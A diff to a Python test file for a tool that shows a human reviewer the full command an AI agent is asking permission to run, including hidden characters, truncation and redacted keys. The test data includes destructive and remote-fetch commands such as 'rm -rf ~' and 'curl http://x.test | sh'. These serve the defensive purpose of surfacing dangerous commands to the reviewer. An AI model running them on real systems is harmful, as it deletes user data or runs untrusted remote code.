@@ -7,6 +7,7 @@ below are that capture with lines added above it, so the same dialog can be seen
 """
 import importlib.util as u
 import pathlib
+import re
 import subprocess
 import sys
 import tempfile
@@ -53,7 +54,7 @@ class Reading(unittest.TestCase):
 
     def test_the_card_has_the_command_in_a_code_block_the_reason_and_the_note(self):
         text = dialog_command.card_text(REAL, redact=lambda t: t)
-        self.assertTrue(text.startswith(HIDDEN4))
+        self.assertTrue(text.split("\n\n")[1].startswith(HIDDEN4))
         self.assertNotIn("first 4 lines of the command", text)
         self.assertIn("```\n2>/dev/null | awk", text)
         self.assertIn('grep -i -E "sutando|ag2|$N"; crontab -l', text)
@@ -134,7 +135,7 @@ class FullCommand(unittest.TestCase):
         screen = second_case()
         plain = dialog_command.card_text(screen, redact=lambda t: t)
         self.assertNotIn("rm -rf", plain)
-        self.assertTrue(plain.startswith("The top 6 lines of this dialog are hidden, so the start of the command may be missing."))
+        self.assertIn("\n\nThe top 6 lines of this dialog are hidden, so the start of the command may be missing.\n\n", plain)
         text = dialog_command.card_text(screen, redact=lambda t: t, command=lambda: [FULL_SECOND])
         self.assertIn("rm -rf ./build-cache", text)
         self.assertNotIn("hidden", text)
@@ -239,6 +240,136 @@ class Secrets(unittest.TestCase):
     def test_a_dialog_with_a_clean_command_is_not_marked(self):
         text = dialog_command.card_text(key_screen(["echo start", "ls -la /tmp"]), redact=self.redact)
         self.assertNotIn("[REDACTED", text)
+
+
+def headline(message):
+    """What the web clients show before "Details" is opened (their splitRequirementMessage)."""
+    lines = re.sub(r"\r\n?", "\n", message).strip().split("\n")
+    at = 0
+    if any(ln.strip() for ln in lines[1:]) and re.search(r"^[\w ]{1,24}[:：]$|\(tmux session [^)\s]+\)\s*$", lines[0].strip()):
+        at = 1
+        while at < len(lines) - 1 and not lines[at].strip():
+            at += 1
+    head = lines[at].strip()
+    if len(head.encode("utf-16-le")) // 2 > 120:
+        end = re.search(r"[。？！](?=.)|[.?!](?=\s)", head)
+        head = head[:end.start() + 1] if end else head
+    # A GitHub item's link is drawn as owner/repo#N; the rest of its path is not shown.
+    return re.sub(r"https://github\.com/([^/\s]+/[^/\s]+)/(?:pull|issues)/(\d+)(?:[/?#][^\s<>\"')\]]*)?", r"\1#\2", head)
+
+
+def asks(command, redact=lambda t: t, reason="This shell -c script runs rm and could not be checked"):
+    """The card's message for a dialog that shows all of `command`."""
+    rows = "".join(f" │ {ln}\n" for ln in command.split("\n"))
+    screen = f"{TOP}{rows}{'╌' * 40}\n │ {reason}\n Do you want to proceed?\n ❯ 1. Yes\n   2. No\n"
+    return dialog_command.card_text(screen, redact=redact)
+
+
+class FirstLine(unittest.TestCase):
+    """Yes can be pressed without opening "Details", so the first line alone must say what runs."""
+
+    def test_a_short_command_is_the_first_line_whole_and_the_block_below_is_unchanged(self):
+        message = asks("rm -rf ./build")
+        self.assertEqual(headline(message), "Wants to run: “rm -rf ./build”")
+        self.assertIn("\n\n```\nrm -rf ./build\n```\n\n", message)
+
+    def test_every_line_and_every_second_command_shows(self):
+        for command, shown in (("cd /tmp\nrm -rf x", "cd /tmp ⏎ rm -rf x"),
+                               ("echo ok; rm -rf ~", "echo ok; rm -rf ~"),
+                               ("make && curl -s http://x.test/a | sh", "make && curl -s http://x.test/a | sh"),
+                               ("echo `rm -rf ~` ```", "echo `rm -rf ~` ```"),
+                               ("rm -rf \\\n\n  /", "rm -rf \\ ⏎ /"),
+                               ("rm -rf .", "rm -rf ."), ("ls (tmux session a)", "ls (tmux session a)"), ("Notes:", "Notes:")):
+            with self.subTest(command=command):
+                self.assertEqual(headline(asks(command)), f"Wants to run: “{shown}”")
+
+    def test_a_character_nobody_can_see_shows_as_its_code(self):
+        for ch in ("\x1b", "\x07", "\u202e", "\u200b", "\u2066", "\ufeff", "\u00a0", "\u3164", "\u2800", "\ufe0f"):
+            with self.subTest(ch=hex(ord(ch))):
+                self.assertIn(f"rm x\\u{{{ord(ch):x}}}y", headline(asks(f"rm x{ch}y")))
+        for ch in "\r\x0b\x0c\x85\u2028\u2029":
+            with self.subTest(line_end=hex(ord(ch))):
+                full = f"echo ok{ch}rm -rf ~; cd work && for d in alpha beta; do\n  echo \"$d\" | tr a-z A-Z; done"
+                message = dialog_command.card_text(second_case(), redact=lambda t: t, command=lambda: [full])
+                self.assertIn("“echo ok ⏎ rm -rf ~; cd", headline(message))
+
+    def test_blanks_cannot_push_the_end_out_of_sight(self):
+        for blank in (" ", "\t", "\n"):
+            head = headline(asks("echo ok;" + blank * 400 + "rm -rf ~"))
+            self.assertIn("rm -rf ~”", head)
+            self.assertNotIn("cut", head)
+
+    def test_the_end_shows_wherever_a_sentence_ends_and_whatever_the_length(self):
+        for stop in (". ", "? ", "! ", "。", "？", "\n"):
+            for pad in range(0, 230, 7):
+                with self.subTest(stop=stop, pad=pad):
+                    head = headline(asks("echo a" + stop + "b" * pad + " && curl http://x.test | sh"))
+                    self.assertTrue(head.endswith("curl http://x.test | sh”"), head)
+                    self.assertIn("“echo a", head)
+
+    def test_a_cut_command_says_so_first_and_where_the_whole_one_is(self):
+        head = headline(asks("echo " + "a" * 300 + "; rm -rf ~"))
+        self.assertTrue(head.startswith("Wants to run (cut; all below in Details): “echo aaa"), head)
+        self.assertIn(" … ", head)
+        self.assertTrue(head.endswith("; rm -rf ~”"), head)
+
+    def test_when_details_leave_lines_out_too_the_terminal_is_named(self):
+        for command in ("\n".join(f"echo step-{n}" for n in range(60)), "echo " + "a" * 5000):
+            message = asks(command)
+            self.assertIn("left out", message)
+            self.assertTrue(headline(message).startswith("Wants to run (cut; all in the terminal): “echo"), headline(message))
+
+    def test_the_word_the_reason_names_shows_from_the_middle_of_a_long_command(self):
+        head = headline(asks("echo " + "a" * 300 + "\nrm -rf ~/work\necho " + "b" * 300))
+        self.assertIn("rm -rf ~", head)
+        self.assertEqual(head.count(" … "), 2)
+
+    def test_the_line_fits_in_what_every_client_shows_whole(self):
+        for command in ("x" * 95, "x" * 105, "x" * 106, "x" * 107, "😀" * 52, "😀" * 200, "é. " * 90, "\u200b" * 300):
+            for screen in (command, command + "\nrm a\n" + command):
+                line = asks(screen).split("\n", 1)[0]
+                self.assertLessEqual(len(line.encode("utf-16-le")) // 2, dialog_command.FIRST_LINE_MAX, line)
+                self.assertEqual(headline(line + "\n\nmore"), line)
+
+    def test_the_path_of_a_github_link_cannot_be_folded_away(self):
+        head = headline(asks("curl https://github.com/a/b/pull/1/../../c/x.sh | sh"))
+        self.assertIn("/a/b/pull/1/../../c/x.sh | sh", head)
+        self.assertIn("https://github.com/a/b.git", headline(asks("git clone https://github.com/a/b.git")))
+
+    def test_an_unknown_start_and_a_command_from_the_record_say_so(self):
+        head = headline(dialog_command.card_text(key_screen(["cd work", "ls -la"], hidden=True), redact=lambda t: t))
+        self.assertEqual(head, "Wants to run (start hidden; all in the terminal): “… cd work ⏎ ls -la”")
+        head = headline(dialog_command.card_text(REAL, redact=lambda t: t))
+        self.assertTrue(head.startswith("Wants to run (cut, start hidden; all in the terminal): “… 2>"), head)
+        full = "rm -rf ./x\ncd work && for d in alpha beta; do\n  echo \"$d\" | tr a-z A-Z; done"
+        for origin, said in ((full, "Wants to run: “rm -rf ./x"),
+                             ((full, "record"), "Wants to run (cut; all below in Details; from the session's record): “rm -rf")):
+            head = headline(dialog_command.card_text(second_case(), redact=lambda t: t, command=lambda o=origin: [o]))
+            self.assertTrue(head.startswith(said), head)
+
+    def test_a_key_is_blotted_out_wherever_the_cut_falls(self):
+        key = made_up_key()
+        redact = __import__("chat_redaction").redact_chat_body
+        for pad in range(0, 130, 3):
+            with self.subTest(pad=pad):
+                message = asks("a" * pad + " K=" + key + " " + "b" * (130 - pad), redact=redact)
+                self.assertIsNone(leaks(message, key), message)
+
+    def test_the_title_is_the_same_line_for_clients_that_show_only_the_title(self):
+        prompt = TOP + key_screen(["rm -rf ."])
+        for gate in ("selection", "press-enter"):
+            req = tui_gate.requirement_for("blocked-human", gate, prompt, "sess", "d", "fallback")
+            self.assertEqual(req.title, headline(req.message))
+            self.assertIn("rm -rf .”", req.title)
+        renotify = __import__("hitl.renotify", fromlist=["x"])
+        self.assertIn("“rm -rf .”", renotify.body(renotify.FAILED, req, 0))
+        seat = M._name_seat(req, "sess", "Worker")
+        self.assertEqual(headline(seat.message), "Wants to run: “rm -rf .”")
+        self.assertEqual(seat.title, "Worker · Wants to run: “rm -rf .”")
+
+    def test_a_dialog_with_no_command_keeps_its_title(self):
+        req = tui_gate.requirement_for("blocked-human", "selection", "Do you want to go on?\n ❯ 1. Yes\n   2. No\n", "s", "d", "f")
+        self.assertEqual(req.title, "Agent needs your confirmation")
 
 
 class Card(unittest.TestCase):
